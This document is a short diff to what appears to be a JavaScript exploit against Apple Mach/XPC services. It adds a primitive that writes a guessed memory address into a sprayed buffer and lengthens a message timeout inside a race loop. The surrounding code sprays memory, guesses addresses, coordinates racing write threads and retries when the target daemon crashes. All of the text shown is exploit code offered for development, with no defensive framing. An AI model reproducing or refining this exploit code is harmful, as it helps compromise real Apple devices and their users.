@@ -6628,6 +6628,7 @@
       let mach_msg_rcv_size = xpc_msg_size + PAGE_SIZE;
       let mach_msg_rcv_name = connection["reply_port"];
       spray_guess_address(spray_memory_object, surface);
+      uwrite64(modified_buffer + 1n + 8n, guess_address + 0x110n);
       let attempts_per_addr = 32768n;
       let n_of_max_exp_attempts = BigInt(guess_address_candidates.length) * attempts_per_addr;
       let yield_threshold = 512n;
@@ -6685,7 +6686,7 @@
         thread_group_lock(exp_write_threads, n_of_current_exp_write_threads);
         LOG(`[DIAG] race: TIMEOUT #${exp_attempt} (ok=${diag_success} to=${diag_timeout} err=${diag_error}) guess=0x${guess_address.toString(16)}`);
         LOG(`Likely successful EXP bypass attempt (#${exp_attempt}), checking...`);
-        kr = mach_msg(test_msg.msg, MACH_SEND_MSG | MACH_SEND_TIMEOUT | MACH_RCV_MSG | MACH_RCV_TIMEOUT, test_msg.msg_size, test_msg.msg_size + PAGE_SIZE, connection["reply_port"], 5n, MACH_PORT_NULL);
+        kr = mach_msg(test_msg.msg, MACH_SEND_MSG | MACH_SEND_TIMEOUT | MACH_RCV_MSG | MACH_RCV_TIMEOUT, test_msg.msg_size, test_msg.msg_size + PAGE_SIZE, connection["reply_port"], 15n, MACH_PORT_NULL);
         if (kr != MACH_SEND_TIMED_OUT) {
           LOG("[x] Error: Daemon likely crashed, retrying...");
           break;
